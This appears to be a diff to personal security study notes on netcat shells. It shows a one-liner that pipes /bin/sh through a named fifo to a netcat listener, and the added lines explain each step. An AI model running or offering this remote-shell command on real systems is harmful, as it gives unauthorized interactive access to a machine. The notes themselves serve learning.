@@ -25,3 +25,7 @@ Reverse Shell: the listener is the attacker machine
 - (in linux)
 - rm -f /tmp/fifo; mkfifo /tmp/fifo; cat /tmp/fifo | /bin/sh -i 2>&1 | nc -l [port number]> /tmp/fifo
 _______________________________________________________________^ redirect std. error to std. out  
+
+1. what i receive from nc connection store it inside fifo file (pwd)
+2. send fifo file contents to the shell
+3. output of executing command on shell will be sent through me to the receiver machine  
